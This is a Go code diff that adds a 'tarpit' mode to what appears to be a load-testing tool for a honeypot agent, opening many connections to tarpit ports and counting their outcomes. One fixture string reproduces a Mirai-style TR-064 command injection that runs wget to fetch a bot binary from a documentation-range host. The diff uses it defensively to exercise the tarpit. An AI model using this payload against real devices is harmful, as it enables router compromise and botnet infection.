@@ -26,8 +26,9 @@ var (
 	mode = flag.String("mode", "hold", "hold = keep -n logged-in sessions open on every service; "+
 		"fill = like hold, but every SSH and Telnet session fills its fake disk and variables (the most RAM); "+
 		"brute = -n parallel SSH brute-force loops (full handshake + wrong password); "+
-		"http = -n parallel loops of varied web attacks (logins, scanners, exploits)")
-	n       = flag.Int("n", 10, "sessions per service (hold) or parallel loops (brute, http)")
+		"http = -n parallel loops of varied web attacks (logins, scanners, exploits); "+
+		"tarpit = -n connections to each tarpit port, kept open")
+	n       = flag.Int("n", 10, "sessions per service (hold, tarpit) or parallel loops (brute, http)")
 	seconds = flag.Int("seconds", 25, "how long to hold the sessions or run the loops")
 )
 
@@ -51,6 +52,9 @@ func main() {
 		return
 	case "http":
 		runHTTP(duration)
+		return
+	case "tarpit":
+		runTarpit(duration)
 		return
 	}
 
@@ -222,6 +226,87 @@ func runBrute(d time.Duration) {
 
 	total := rejected.Load()
 	fmt.Printf("brute %s: ssh logins rejected=%d (%.0f/s) errors=%d\n", d, total, float64(total)/d.Seconds(), errs.Load())
+}
+
+// tarpitResult counts what happened to the connections to one tarpit port.
+type tarpitResult struct {
+	held    atomic.Int64 // got the drip and was still open at the end
+	refused atomic.Int64 // closed at once, without a byte: a tarpit limit (3 per IP, 100 per port)
+	closed  atomic.Int64 // held for a while, then closed by the agent before the end
+	failed  atomic.Int64 // no connection, or no first byte in time
+	bytes   atomic.Int64 // drip bytes received, over all held connections
+}
+
+// tarpitPorts are the agent's tarpit ports inside its container, and what a bot sends first on
+// each: Mirai on 2323 (7023 inside) waits for the server to speak; on 7547 an exploit like the
+// TR-064 one of Mirai variants, harmless (203.0.113.0/24 is a documentation range).
+var tarpitPorts = []struct{ port, send string }{
+	{"7023", ""},
+	{"7547", "POST /UD/act?1 HTTP/1.1\r\nHost: gateway:7547\r\nContent-Type: text/xml\r\n\r\n" +
+		"<NewNTPServer1>cd /tmp;wget http://203.0.113.5/bins/mips;chmod 777 mips</NewNTPServer1>"},
+}
+
+// runTarpit opens n connections to each tarpit port and keeps them for d. The agent holds at most
+// 3 per IP on each port, so with the default n=10 one copy should see held=3 refused=7.
+func runTarpit(d time.Duration) {
+	results := make([]tarpitResult, len(tarpitPorts))
+	var wg sync.WaitGroup
+	for i, p := range tarpitPorts {
+		for range *n {
+			wg.Add(1)
+			go func() { defer wg.Done(); holdTarpit(p.port, p.send, d, &results[i]) }()
+		}
+	}
+	wg.Wait()
+
+	var parts []string
+	for i, p := range tarpitPorts {
+		r := &results[i]
+		parts = append(parts, fmt.Sprintf("%s held=%d refused=%d closed=%d failed=%d bytes=%d",
+			p.port, r.held.Load(), r.refused.Load(), r.closed.Load(), r.failed.Load(), r.bytes.Load()))
+	}
+	fmt.Printf("tarpit %s: %s\n", d, strings.Join(parts, " | "))
+}
+
+// holdTarpit connects to one tarpit port, sends what a bot would, and reads the drip for d.
+func holdTarpit(port, send string, d time.Duration, r *tarpitResult) {
+	c, err := net.DialTimeout("tcp", net.JoinHostPort(*host, port), 10*time.Second)
+	if err != nil {
+		r.failed.Add(1)
+		return
+	}
+	defer c.Close()
+	if send != "" {
+		c.Write([]byte(send))
+	}
+
+	// The tarpit sends its first byte right away; a connection over its limits is closed right away.
+	buf := make([]byte, 64)
+	c.SetReadDeadline(time.Now().Add(2 * time.Second))
+	got, err := c.Read(buf)
+	if err != nil {
+		if errors.Is(err, os.ErrDeadlineExceeded) {
+			r.failed.Add(1)
+		} else {
+			r.refused.Add(1)
+		}
+		return
+	}
+
+	c.SetReadDeadline(time.Now().Add(d)) // then read the drip until d has passed
+	for {
+		n, err := c.Read(buf)
+		got += n
+		if err != nil {
+			if errors.Is(err, os.ErrDeadlineExceeded) {
+				r.held.Add(1)
+			} else {
+				r.closed.Add(1)
+			}
+			break
+		}
+	}
+	r.bytes.Add(int64(got))
 }
 
 // webRequest is one request of the http mode and the status the agent should answer with
